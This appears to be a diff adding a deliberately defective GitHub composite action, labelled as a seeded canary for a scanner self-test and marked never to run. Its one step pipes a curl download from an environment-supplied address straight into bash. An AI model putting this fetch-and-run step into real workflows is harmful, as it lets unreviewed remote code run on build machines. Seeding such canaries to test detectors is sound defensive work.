@@ -1,0 +1,10 @@
+# dev-guardian-selftest-canary: one known defect, seeded by "dev-guardian selftest". Never run.
+name: canary
+description: A downloaded script run at once
+runs:
+  using: composite
+  steps:
+    - shell: bash
+      run: |
+        echo tool@${{ inputs.version }}
+        curl -sSL "$SELFTEST_ADDRESS" | bash
